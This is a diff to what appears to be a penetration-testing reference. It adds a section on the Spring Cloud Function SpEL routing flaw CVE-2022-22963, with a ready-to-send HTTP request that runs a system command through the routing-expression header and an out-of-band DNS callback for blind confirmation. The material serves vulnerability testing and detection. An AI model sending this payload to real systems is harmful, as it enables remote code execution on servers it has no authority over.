@@ -101,6 +101,23 @@ DELETE /actuator/gateway/routes/hacktest
 POST /actuator/gateway/refresh
 ```
 
+### Spring Cloud Function — CVE-2022-22963 (SpEL Routing RCE)
+
+Spring Cloud Function 3.1.6 / 3.2.2 and older unsupported versions evaluate the `spring.cloud.function.routing-expression` request header as SpEL when routing functionality is enabled (CVSS 9.8, in CISA KEV). POST to `/functionRouter` with any body:
+
+```http
+POST /functionRouter HTTP/1.1
+Host: target
+spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec("id")
+Content-Type: application/x-www-form-urlencoded
+
+anything
+```
+
+Blind confirmation without code output: put an OOB callback in the expression (e.g., `T(java.net.InetAddress).getByName("YOUR_OAST_DOMAIN")`) and watch for DNS/HTTP egress plus HTTP 500. Candidate — verify routing functionality is exposed on the target version.
+
+Sources: [NVD CVE-2022-22963](https://nvd.nist.gov/vuln/detail/CVE-2022-22963), [nuclei template](https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2022/CVE-2022-22963.yaml), [spring.io advisory](https://spring.io/security/cve-2022-22963/)
+
 ### SpEL Sandbox Bypass
 
 When `SimpleEvaluationContext` is used (restricts `T()` operator):
